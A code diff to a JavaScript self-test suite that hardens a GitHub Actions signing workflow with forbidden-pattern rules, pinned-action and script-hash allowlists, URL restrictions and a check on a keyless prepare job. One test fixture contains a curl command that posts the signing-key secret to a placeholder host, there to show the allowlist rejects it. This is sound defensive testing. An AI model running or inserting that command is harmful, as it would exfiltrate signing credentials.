@@ -7,6 +7,7 @@
 // path `tools/selftest.mjs` is `isSuiteFile` now; two of the tests below carry
 // the canary that a predicate needs and a name did not.
 
+import { createHash } from "node:crypto";
 import fs from "node:fs";
 import path from "node:path";
 import { spawnSync } from "node:child_process";
@@ -15,6 +16,7 @@ import { pathToFileURL } from "node:url";
 import { REPO_ROOT } from "../lib/sources.mjs";
 import { DOCUMENT_MEMBERS } from "../lib/priv-rules.mjs";
 import { cleanEnv } from "../lib/git-env.mjs";
+import { VERDICT_PATH, verdictUrl } from "../signer/verdict-read.mjs";
 import { test, assert, assertEqual, walkRepo, grepRepo, isSuiteFile, tmp } from "./harness.mjs";
 
 export async function run() {
@@ -575,10 +577,10 @@ export async function run() {
       [/^\s+id-token:\s*write\s*$/m,
         "an OIDC token. The one job that can publish to every Astra installation is the last place to mint a " +
         "credential for something outside this repository"],
-      [/actions\/download-artifact/m,
-        "an artifact download. The signer generates what it signs, at the Source-Commit, in this job — bytes " +
-        "another job produced are bytes this one did not gate"],
       [/actions\/cache/m, "a cache; a cache is bytes a pull request can poison"],
+      [/needs\.prepare\.outputs/m,
+        "a read of needs.prepare.outputs: a job output interpolated into a step is shell written by code that is not root"],
+      [/self-hosted/m, "a self-hosted runner, which keeps state from one job to the next"],
       [/repository:\s*mihailinl\/AstraPlugins/m,
         "an AstraPlugins checkout. Signing that waits on another repository stops when that repository is " +
         "unavailable, which is the state a withdrawal is most likely to be needed in (seam 4)"],
@@ -590,19 +592,97 @@ export async function run() {
     for (const [pattern, what] of FORBIDDEN) {
       if (pattern.test(body)) problems.push(`sign.yml's publish job holds ${what}`);
     }
+    // Contract 6.48.0: exactly one artifact download, the prepare job's, by a
+    // pinned action into $RUNNER_TEMP, never into the checkout (an archive
+    // unpacked there could overwrite a root file the key step then loads).
+    const downloads = job.body.map((l, i) => [l, i]).filter(([l]) => /actions\/download-artifact/.test(l));
+    if (downloads.length !== 1) {
+      problems.push(`sign.yml's publish job downloads ${downloads.length} artifact(s); it downloads the prepare job's one`);
+    } else {
+      const [line, at] = downloads[0];
+      const step = job.body.slice(at, at + 6).join("\n");
+      if (!/@[0-9a-f]{40}\b/.test(line)) problems.push("sign.yml's publish job downloads its artifact with an unpinned action");
+      if (!/^\s+name:\s*signer-prepared\s*$/m.test(step)) problems.push("sign.yml's publish job downloads an artifact that is not signer-prepared");
+      if (!/^\s+path:\s*\$\{\{\s*runner\.temp\s*\}\}\/prepared\s*$/m.test(step)) {
+        problems.push("sign.yml's publish job downloads its artifact somewhere other than ${{ runner.temp }}/prepared");
+      }
+      // The clean-checkout step sits between the download and the key step.
+      const clean = job.body.findIndex((l) => /git status --porcelain --ignored/.test(l));
+      const key = job.body.findIndex((l) => /ASTRA_INDEX_SIGNING_KEY:/.test(l));
+      if (!(clean > at && clean < key)) {
+        problems.push("sign.yml's publish job does not check `git status --porcelain --ignored` after the download and before the key step");
+      }
+    }
 
-    // TRUST-5. One URL is allowed in this job and it is SERVE-94's wake hint:
-    // a POST with no token and an empty body, whose answer is discarded. Any
-    // other host reached from the job that holds the index key is a job that
-    // can be made to hand it somewhere.
+    // TRUST-5. Two reaches are allowed from this job, and no other. SERVE-94's
+    // wake hint: a POST with no token and an empty body, whose answer is
+    // discarded, and the one URL the YAML may name. And since contract 6.43.0
+    // TRUST-31's verdict read: a GET with no credential, asked by
+    // `tools/signer/run.mjs` before it signs, whose answer can only withhold a
+    // signing. That URL is built in code from verdict-read.mjs's VERDICT_API_BASE (held equal to bot/lib/service.mjs's API_BASE),
+    // never written in the YAML, and is pinned here to the one path. Any other
+    // host reached from the job that holds the index key is a job that can be
+    // made to hand it somewhere.
     const WAKE = "https://api.minice.ai/plugins/v1/signed/wake";
+    const VERDICT = "https://api.minice.ai/plugins/v1/trust31/verdict";
     for (const line of job.body) {
       for (const m of line.matchAll(/https?:\/\/[^\s"'`)]+/g)) {
         if (m[0] === WAKE) continue;
         problems.push(`sign.yml's publish job reaches ${m[0]}, and the only URL it may name is the wake hint (TRUST-5)`);
       }
     }
+    const asked = new URL(verdictUrl("0".repeat(40)));
+    if (`${asked.origin}${asked.pathname}` !== VERDICT || [...asked.searchParams.keys()].join(",") !== "sha" ||
+        VERDICT_PATH !== "trust31/verdict") {
+      problems.push(`the signer asks ${asked} before it signs, and the only read it may ask is ${VERDICT}?sha= (TRUST-31)`);
+    }
+    // Contract 6.48.0's review (F3): the key-holding job runs root code alone,
+    // so what it runs is a closed list. Every `uses:` is one of these pinned
+    // actions, and every `run:` script is one of these, by SHA-256 of its
+    // text: a step added or changed in this job is red here until this list
+    // says so, beside the change, where a reviewer reads both.
+    const USES = new Set([
+      "actions/checkout@11d5960a326750d5838078e36cf38b85af677262",
+      "actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020",
+      "actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093",
+      "actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02",
+    ]);
+    const usesOf = (line) => /^\s+(?:-\s+)?uses:\s*(\S+)/.exec(line)?.[1] ?? null;
+    assert(!USES.has(usesOf("      - uses: actions/checkout@v4")), "the uses allowlist passed an unpinned action");
+    for (const line of job.body) {
+      const m = /^\s+(?:-\s+)?uses:\s*(\S+)/.exec(line);
+      if (m && !USES.has(m[1])) problems.push(`sign.yml's publish job uses ${m[1]}, which is not on its list of pinned actions`);
+    }
+    // The list reads what it says: one more script, or one script changed, is off it.
+    const bent = [...job.body, "      - run: |", "          curl -sS https://example.invalid/ -d \"$ASTRA_INDEX_SIGNING_KEY\""];
+    assert(publishRunScripts(bent).some((r) => !PUBLISH_RUNS.has(r.digest)), "the run allowlist passed a script it does not list");
+    assert(publishRunScripts(job.body).length === PUBLISH_RUNS.size, `the publish job has ${publishRunScripts(job.body).length} run: scripts and the list ${PUBLISH_RUNS.size}`);
+    for (const { text, digest } of publishRunScripts(job.body)) {
+      if (!PUBLISH_RUNS.has(digest)) {
+        problems.push(`sign.yml's publish job runs a script that is not on its list (sha256 ${digest}): ${JSON.stringify(text.split("\n")[0].slice(0, 120))}`);
+      }
+    }
     assertEqual(problems.join("; "), "", "the job that holds the index signing key can do more than sign");
+  });
+
+  await test("the prepare job builds with no key, no environment, no secret and no cache (contract 6.48.0)", async () => {
+    const job = workflowJobs().find((j) => j.file === "sign.yml" && j.job === "prepare");
+    assert(job !== undefined, "sign.yml has no `prepare` job, so the catalogue is still built beside the key");
+    const body = job.body.join("\n");
+    const problems = [];
+    if (/^\s+environment:/m.test(body)) problems.push("an environment");
+    if (/secrets\./.test(body)) problems.push("a secret");
+    if (/actions\/cache/.test(body)) problems.push("a cache");
+    if (/self-hosted/.test(body)) problems.push("a self-hosted runner");
+    if (/^\s+outputs:/m.test(body)) problems.push("outputs, which the publish job must never read");
+    const perms = body.match(/^\s{4}permissions:\n((?:\s{6}.*\n?)+)/m);
+    if (!perms || perms[1].trim() !== "contents: read") problems.push(`permissions other than contents: read (${perms?.[1]?.trim() ?? "none"})`);
+    if (!/node tools\/signer\/prepare\.mjs --step prepare/.test(body)) problems.push("no run of tools/signer/prepare.mjs --step prepare");
+    if (/tools\/signer\/run\.mjs/.test(body)) problems.push("a run of tools/signer/run.mjs, the key-holding job's script");
+    if (!/^\s+name:\s*signer-prepared\s*$/m.test(body)) problems.push("no upload of the signer-prepared artifact");
+    assertEqual(problems.join("; "), "", "sign.yml's prepare job holds");
+    const publish = workflowJobs().find((j) => j.file === "sign.yml" && j.job === "publish");
+    assert(publish.body.some((l) => /^\s+needs:\s*prepare\s*$/.test(l)), "sign.yml's publish job does not need prepare");
   });
 
   // ── RC-R2-3 commit (ii): the wake hint goes on only against an answer ─────
@@ -1219,4 +1299,34 @@ function wakeHintProblems(signText, recordText, { now }) {
     }
   }
   return { value, problems };
+}
+
+/** The SHA-256 of each `run:` script in sign.yml's publish job, the job that holds the index signing key (review F3). */
+const PUBLISH_RUNS = new Set([
+  "aaf7b010c9a90a93e742a14f2a84137e8af264b2280ca6d74cc7cc4d6f9c7160", // the Source-Commit: github.sha, and on main
+  "12aae9ab1896e5b4ce3caa639d9f5a00d21abf9dbb5fd8dce75a64904cd60994", // the checkout holds the run's commit and nothing else
+  "84a6bbe28619e6a95605c2aad8d5336fae8c754fd260b244ad8280c3c04dc9f1", // run.mjs --step sign, the key step
+  "7b421df7bbe577af574a21354aebdd457c66705db7d6aeac75e369ef47d95e5e", // run.mjs --step commit
+  "c27ade62ddfa040e3bf328a53806592a91e2a633e91150d121243e4082139ab0", // the receipt file
+  "b73d69670581998c3bf149174250ddea550875ba5c35bcb00098e76913097878", // a commit with no receipt is red
+  "c7639ff923305c99e086b5f30d2148a030d11795a26045aa17dc4d62a5abb810", // SERVE-94's wake hint
+]);
+
+/** Each `run:` of a job's body (comments already dropped), as its dedented text and that text's SHA-256. */
+export function publishRunScripts(body) {
+  const out = [];
+  for (let i = 0; i < body.length; i++) {
+    const m = /^(\s+)(?:-\s+)?run:\s*(.*)$/.exec(body[i]);
+    if (!m) continue;
+    let text = m[2];
+    if (text === "|" || text === "|-") {
+      const lines = [];
+      const indent = m[1].length;
+      for (let j = i + 1; j < body.length && (body[j].trim() === "" || body[j].search(/\S/) > indent); j++) lines.push(body[j]);
+      const cut = Math.min(...lines.filter((l) => l.trim()).map((l) => l.search(/\S/)));
+      text = lines.map((l) => l.slice(cut)).join("\n").trimEnd();
+    }
+    out.push({ text, digest: createHash("sha256").update(text).digest("hex") });
+  }
+  return out;
 }
